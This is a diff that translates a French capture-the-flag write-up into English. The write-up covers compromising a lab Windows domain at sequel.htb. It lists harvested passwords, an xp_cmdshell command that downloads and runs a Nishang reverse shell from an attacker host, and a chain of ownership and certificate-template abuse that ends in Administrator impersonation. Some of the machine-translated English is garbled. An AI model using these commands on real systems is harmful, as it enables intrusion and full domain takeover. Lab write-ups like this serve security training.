@@ -34,28 +34,28 @@ layout:
 * WriteOwner CA\_SVC User \[Privilege Escalation]
 {% endhint %}
 
-Dans ce test de pénétration sur un environnement Windows, nous disposons des identifiants pour le compte suivant :
+In this Windows environment penetration test, we have the following credentials:
 
 * username: `rose`
 * password: `KxEPkKe6R8su`
 
-## Reconnaissance
+## Recognition
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
-
-<figure><img src="../../../.gitbook/assets/{1C6BA14D-DD50-4D49-9B51-24A06653C7EA}.png" alt="" width="563"><figcaption></figcaption></figure>
-
-**Vérification de la Connectivité VPN**
-
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/{1C6BA14D-DD50-4D49-9B51-24A06653C7EA}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**VPN Connectivity Check**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Check VPN connectivity to ensure stable communication with the target machine.
+
+<figure><img src="../../../.gitbook/assets/{1C6BA14D-DD50-4D49-9B51-24A06653C7EA}.png" alt="" width="563"><figcaption></figcaption></figure>
+
+**Open Port Discovery with Nmap:**
+
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.51 -oG allPorts
@@ -63,15 +63,15 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.51 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{1A179949-EA1B-449E-9AFF-760622D5C811}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Open Port Analysis with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard `(53,88,135,139,389,445,464,593,636,1433,3268,3269,5985,9389,47001,49664,49665,49666,49667,49685,49686,49689,49694,49716,49737,49804)`
+Using the extractPorts function to in a concise format display open ports and copy them into the `(53,88,135,139,389,445,464,593,636,1433,3268,3269,5985,9389,47001,49664,49665,49666,49667,49685,49686,49689,49694,49716,49737,49804)` clipboard
 
 <figure><img src="../../../.gitbook/assets/image (2719).png" alt=""><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port Version Scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p53,88,135,139,389,445,464,593,636,1433,3268,3269,5985,9389,47001,49664,49665,49666,49667,49685,49686,49689,49694,49716,49737,49804 10.10.11.51 -oN targeted
@@ -81,7 +81,7 @@ nmap -sCV -p53,88,135,139,389,445,464,593,636,1433,3268,3269,5985,9389,47001,496
 
 <figure><img src="../../../.gitbook/assets/image (2721).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP:
+To resolve domain names to IP addresses via DNS, the domain name associated with its IP address is inserted into the `/etc/hosts` file:
 
 <figure><img src="../../../.gitbook/assets/image (2722).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -89,7 +89,7 @@ Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fi
 
 **Validation de l'utilisateur avec CrackMapExec**
 
-Nous confirmons que l'utilisateur `rose` existe sur le contrôleur de domaine (DC) :
+We confirm that the `rose` user exists on the domain controller (DC):
 
 ```bash
 crackmapexec smb 10.10.11.51 -u 'rose' -p 'KxEPkKe6R8su'
@@ -97,30 +97,30 @@ crackmapexec smb 10.10.11.51 -u 'rose' -p 'KxEPkKe6R8su'
 
 <figure><img src="../../../.gitbook/assets/image (2723).png" alt=""><figcaption></figcaption></figure>
 
-**Exploration des partages SMB**
+**Exploration of SMB shares**
 
-Nous listons les partages accessibles avec la commande `--shares` :
+We list accessible shares with the `--shares` command:
 
 ```bash
 crackmapexec smb 10.10.11.51 -u 'rose' -p 'KxEPkKe6R8su' --shares
 ```
 
-**Résultat** : Deux dossiers intéressants sont visibles :
+**Result**: Two interesting folders are visible:
 
 * `Users`
 * `Accounting Department`
 
 <figure><img src="../../../.gitbook/assets/image (2724).png" alt=""><figcaption></figcaption></figure>
 
-**Connexion au partage SMB avec smbclient**
+** Connect to SMB sharing with smbclient**
 
-Nous accédons au dossier **Accounting Department** :
+We access **Accounting Department**:
 
 ```bash
 smbclient '//10.10.11.51/Accounting Department' -U rose
 ```
 
-Dans ce répertoire, nous récupérons deux fichiers Excel :
+In this directory, we recover two Excel files:
 
 ```powershell
 get accounting_2024.xlsx
@@ -131,19 +131,19 @@ get accounts.xlsx
 
 **Identification du format des fichiers**
 
-Avec la commande `file`, nous déterminons que ces fichiers sont en réalité des archives ZIP.
+With the `file` command, we determine that these files are actually ZIP archives.
 
 <figure><img src="../../../.gitbook/assets/image (2727).png" alt=""><figcaption></figcaption></figure>
 
 **Extraction des fichiers ZIP**
 
-Nous décompressons les fichiers récupérés :
+We decompress the recovered files:
 
 <figure><img src="../../../.gitbook/assets/image (2728).png" alt=""><figcaption></figcaption></figure>
 
-**Recherche des informations sensibles**
+**Search for sensitive information**
 
-Nous filtrons les fichiers extraits pour trouver des informations contenant le mot-clé **password** :
+We filter the extracted files to find information containing the keyword **password**:
 
 ```bash
 find . -type f -name "*.txt" -exec grep -iH "password" {} +
@@ -151,15 +151,15 @@ find . -type f -name "*.txt" -exec grep -iH "password" {} +
 
 <figure><img src="../../../.gitbook/assets/image (2729).png" alt=""><figcaption></figcaption></figure>
 
-**Résultat** : Un fichier nommé `shareStrings.xml` contient une liste d'utilisateurs et de mots de passe.
+**Result**: A file named `shareStrings.xml` contains a list of users and passwords.
 
 <img src="../../../.gitbook/assets/file.excalidraw (2).svg" alt="" class="gitbook-drawing">
 
 <table><thead><tr><th width="141">First Name</th><th width="135">Last Name</th><th width="174">Email</th><th width="107">Username</th><th>Password</th></tr></thead><tbody><tr><td>Angela</td><td>Martin</td><td>angela@sequel.htb</td><td>angela</td><td>0fwz7Q4mSpurIt99</td></tr><tr><td>Oscar</td><td>Martinez</td><td>oscar@sequel.htb</td><td>oscar</td><td>86LxLBMgEWaKUnBG</td></tr><tr><td>Kevin</td><td>Malone</td><td>kevin@sequel.htb</td><td>kevin</td><td>Md9Wlq1E5bZnVDVo</td></tr><tr><td></td><td></td><td>sa@sequel.htb</td><td>sa</td><td>MSSQLP@ssw0rd!</td></tr></tbody></table>
 
-**Test des identifiants avec CrackMapExec**
+**Test IDs with CrackMapExec**
 
-Nous utilisons les identifiants récupérés pour valider les comptes :
+We use recovered credentials to validate accounts:
 
 ```bash
 crackmapexec smb 10.10.11.51 -u 'angela' -p '0fwz7Q4mSpurIt99'
@@ -168,7 +168,7 @@ crackmapexec smb 10.10.11.51 -u 'kevin' -p 'Md9Wlq1E5bZnVDVo'
 crackmapexec smb 10.10.11.51 -u 'sa' -p 'MSSQLP@ssw0rd!'
 ```
 
-**Résultat** : Seul l'utilisateur `oscar` est valide.
+**Result**: Only the `oscar` user is valid.
 
 <figure><img src="../../../.gitbook/assets/image (2730).png" alt=""><figcaption></figcaption></figure>
 
@@ -176,13 +176,13 @@ crackmapexec smb 10.10.11.51 -u 'sa' -p 'MSSQLP@ssw0rd!'
 
 **Port 1433 (MSSQL)**
 
-Le port 1433 est ouvert, ce qui indique qu'un serveur Microsoft SQL est en écoute. Nous allons tester les connexions avec les différents utilisateurs récupérés précédemment.
+Port 1433 is open, which indicates that a Microsoft SQL server is listening. We will test the connections with the different users recovered previously.
 
 <figure><img src="../../../.gitbook/assets/{5DAC77A9-4CF2-4701-A954-52F22B15CFB8}.png" alt=""><figcaption></figcaption></figure>
 
-**Test de connexion MSSQL**
+**MSSQL connection test**
 
-Nous utilisons `mssqlclient.py` pour tenter de nous connecter :
+We use `mssqlclient.py` to try to connect:
 
 ```bash
 mssqlclient.py sequel.htb/angela@10.10.11.51
@@ -192,7 +192,7 @@ mssqlclient.py sequel.htb/kevin@10.10.11.51
 
 <figure><img src="../../../.gitbook/assets/image (2731).png" alt=""><figcaption></figcaption></figure>
 
-**Résultat** : Seul l'utilisateur `sa` fonctionne.
+**Result**: Only the user `sa` works.
 
 ```bash
 mssqlclient.py sequel.htb/sa@10.10.11.51
@@ -202,15 +202,15 @@ mssqlclient.py sequel.htb/sa@10.10.11.51
 
 ### Reverse Shell via MSSQL
 
-**Activation de l'exécution des commandes**
+**Enable command execution**
 
-Pour exécuter des commandes système, nous activons `xp_cmdshell` :
+To execute system commands, we activate `xp_cmdshell`:
 
 ```sql
 enable_xp_cmdshell
 ```
 
-Nous testons ensuite avec une commande simple, comme `ipconfig` :
+We then test with a simple command, like `ipconfig`:
 
 ```sql
 xp_cmdshell ipconfig
@@ -218,35 +218,35 @@ xp_cmdshell ipconfig
 
 <figure><img src="../../../.gitbook/assets/image (2733).png" alt=""><figcaption></figcaption></figure>
 
-**Préparation de l'écoute sur notre machine**
+**Preparation of listening on our machine**
 
-Nous lançons un écouteur sur le port 4444 :
+We're launching a headphone at port 4444:
 
 ```bash
 rlwrap nc -nvlp 4444
 ```
 
-**Téléchargement d'un script PowerShell**
+**Download a PowerShell script**
 
-Nous préparons un script PowerShell nommé `PS.ps1` qui inclut une commande de reverse shell. À la fin du script, nous ajoutons la ligne suivante :
+We are preparing a PowerShell script called `PS.ps1` that includes a shell reverse command. At the end of the script, we add the following line:
 
 {% embed url="https://raw.githubusercontent.com/samratashok/nishang/refs/heads/master/Shells/Invoke-PowerShellTcp.ps1" %}
 
-À la fin du script, nous ajoutons la ligne suivante :
+At the end of the script, we add the following line:
 
 ```bash
 Invoke-PowerShellTcp -Reverse -IPAddress 10.10.14.30 -Port 4444
 ```
 
-Nous hébergeons ce script sur un serveur web local :
+We host this script on a local web server:
 
 ```bash
 python3 -m http.server 80
 ```
 
-**Exécution du reverse shell**
+**Execution of reverse shell**
 
-Depuis le serveur MSSQL, nous exécutons la commande suivante pour télécharger et exécuter le script PowerShell :
+From the MSSQL server, we execute the following command to download and run the PowerShell script:
 
 ```sql
 xp_cmdshell powershell -NoP -NonI -Command "iex (New-Object Net.WebClient).DownloadString(''http://10.10.14.30/PS.ps1'')"
@@ -256,18 +256,18 @@ xp_cmdshell powershell -NoP -NonI -Command "iex (New-Object Net.WebClient).Downl
 
 ## Pivoting User Ryan
 
-**Découverte de nouveaux identifiants**
+**Discovered new credentials**
 
-En explorant le système, nous découvrons un répertoire nommé **SQL2019** à la racine. À l'intérieur, nous trouvons les identifiants suivants :
+By exploring the system, we discover a directory named **SQL2019** at the root. Inside, we find the following credentials:
 
 * Username : `ryan`
 * Password: `WqSZAF6CysDQbGb3`
 
 <figure><img src="../../../.gitbook/assets/image (2735).png" alt=""><figcaption></figcaption></figure>
 
-**Validation des identifiants avec CrackMapExec**
+**Validation of IDs with CrackMapExec**
 
-Nous vérifions si ces identifiants sont valides :
+We check if these credentials are valid:
 
 ```bash
 crackmapexec smb 10.10.11.51 -u 'sql_svc' -p 'WqSZAF6CysDQbGb3'
@@ -275,11 +275,11 @@ crackmapexec smb 10.10.11.51 -u 'sql_svc' -p 'WqSZAF6CysDQbGb3'
 
 <figure><img src="../../../.gitbook/assets/{AD153988-E170-46EE-AF57-EF695FA69257}.png" alt=""><figcaption></figcaption></figure>
 
-En explorant les répertoires partagés, nous identifions un utilisateur nommé `ryan`. Nous testons les mêmes identifiants que pour `sql_svc` :
+By exploring shared directories, we identify a user named `ryan`. We test the same credentials as for `sql_svc`:
 
 <figure><img src="../../../.gitbook/assets/image (2736).png" alt=""><figcaption></figcaption></figure>
 
-**Résultat** : Les identifiants fonctionnent également pour l'utilisateur `ryan`.
+**Result**: Identifiers also work for the user `ryan`.
 
 ```bash
 crackmapexec smb 10.10.11.51 -u 'ryan' -p 'WqSZAF6CysDQbGb3'
@@ -303,7 +303,7 @@ evil-winrm -i 10.10.11.51 -u 'ryan' -p 'WqSZAF6CysDQbGb3'
 
 ### BloodHund-python Enumeration
 
-Commande utilisée :
+Command used:
 
 ```bash
 bloodhound-python -u "ryan" -p "WqSZAF6CysDQbGb3" -d sequel.htb -ns 10.10.11.51 -c All
@@ -314,13 +314,13 @@ bloodhound-python -u "ryan" -p "WqSZAF6CysDQbGb3" -d sequel.htb -ns 10.10.11.51 
 ## WriteOwner:
 
 **Observation :**\
-L'utilisateur **Ryan** possède l'autorisation `WriteOwner` sur le compte **CA\_SVC**, qui est également l'émetteur du certificat. Cela signifie que nous pouvons modifier le propriétaire du compte **CA\_SVC** pour y associer **Ryan**.
+The **Ryan** user has the `WriteOwner` authorization in the **CA\ SVC** account, which is also the certificate issuer. This means that we can modify the account owner **CA\ SVC** to associate **Ryan**.
 
 <figure><img src="../../../.gitbook/assets/image (2788).png" alt=""><figcaption></figcaption></figure>
 
 ### Prise de contrôle de CA\_SVC avec BloodyAD
 
-#### Changement du propriétaire du compte
+#### Change of account owner
 
 {% code overflow="wrap" %}
 ```bash
@@ -328,11 +328,11 @@ bloodyAD --host '10.10.11.51' -d 'sequel.htb' -u 'ryan' -p 'WqSZAF6CysDQbGb3' se
 ```
 {% endcode %}
 
-La commande utilise BloodyAD pour modifier le propriétaire de **CA\_SVC** et le définir sur **Ryan**. En tant que propriétaire, **Ryan** peut maintenant modifier les autorisations associées au compte.
+The command uses BloodyAD to modify the owner of **CA\ SVC** and define it on **Ryan**. As owner, **Ryan** can now change the authorities associated with the account.
 
 ### Modification des permissions avec Dacledit
 
-#### Accorder des permissions complètes à Ryan
+#### Give full permission to Ryan
 
 {% code overflow="wrap" %}
 ```bash
@@ -340,13 +340,13 @@ dacledit.py -action write -rights FullControl -principal ryan -target ca_svc seq
 ```
 {% endcode %}
 
-Cette commande modifie la **DACL** (Discretionary Access Control List) du compte **CA\_SVC** pour accorder un contrôle total à **Ryan**. Cela permet à Ryan de réinitialiser le mot de passe ou de manipuler les clés d'authentification.
+This command modifies the **DACL** (Discretionary Access Control List) of the **CA\ SVC** account to give total control to **Ryan**. This allows Ryan to reset the password or manipulate authentication keys.
 
 <figure><img src="../../../.gitbook/assets/image (2795).png" alt=""><figcaption></figcaption></figure>
 
 ### Extraction des informations d'identification fantômes (Shadow Credentials)
 
-#### Générer et récupérer l'empreinte NT hash
+#### Generate and recover NT hash print
 
 {% code overflow="wrap" %}
 ```bash
@@ -358,11 +358,11 @@ certipy shadow auto -u 'ryan@sequel.htb' -p "WqSZAF6CysDQbGb3" -account 'ca_svc'
 
 NT hash pour **CA\_SVC** : `3b181b914e7a9d5508ea1e20bc2b7fce`
 
-La commande **Certipy** génère une clé d'identification pour **CA\_SVC**, activant l'authentification basée sur un certificat. Un fichier `.ccache` est également généré, ce qui facilite des attaques basées sur Kerberos.
+The **Certipy** command generates an identification key for **CA\ SVC**, enabling certificate-based authentication. A `.ccache` file is also generated, which facilitates Kerberos-based attacks.
 
-### Modification du modèle de certificat
+### Modification of the model certificate
 
-#### Ajuster le modèle DunderMifflinAuthentication
+#### Adjust the DunderMifflinAuthentication model
 
 {% code overflow="wrap" %}
 ```bash
@@ -372,9 +372,9 @@ KRB5CCNAME=$PWD/ca_svc.ccache certipy template  -k -template DunderMifflinAuthen
 
 <figure><img src="../../../.gitbook/assets/image (2794).png" alt=""><figcaption></figcaption></figure>
 
-Cette commande modifie le modèle de certificat **DunderMifflinAuthentication** pour qu’il permette l’émission de certificats avec des privilèges élevés.
+This command modifies the **DunderMifflinAuthentication** certificate template to allow the issuance of certificates with high privileges.
 
-### Émission d’un certificat pour l’administrateur
+### Issuing a certificate for the administrator
 
 #### Demande d’un certificat pour impersonation
 
@@ -386,11 +386,11 @@ certipy req -u ca_svc -hashes '3b181b914e7a9d5508ea1e20bc2b7fce' -ca sequel-DC01
 
 <figure><img src="../../../.gitbook/assets/image (2796).png" alt=""><figcaption></figcaption></figure>
 
-Cette commande demande un certificat au nom de l’Administrateur (`Administrator@sequel.htb`), permettant d’usurper l’identité de ce compte.
+This command requires a certificate on behalf of the Administrator (`Administrator@sequel.htb`), allowing usurping the identity of this account.
 
 ### Authentification en tant qu’Administrateur
 
-#### Utilisation du certificat pour s’authentifier
+#### Use of the certificate to authenticate
 
 ```bash
 certipy auth -pfx administrator_10.pfx -dc-ip 10.10.11.51
@@ -406,7 +406,7 @@ certipy auth -pfx administrator_10.pfx -dc-ip 10.10.11.51
 
 <figure><img src="../../../.gitbook/assets/image (2798).png" alt=""><figcaption></figcaption></figure>
 
-Cette commande s’authentifie en tant qu’Administrateur grâce au certificat obtenu précédemment et récupère le hash NTLM.
+This command authenticates as Administrator with the previously obtained certificate and recovers the NTLM hash.
 
 ### Flag root.txt :)
 
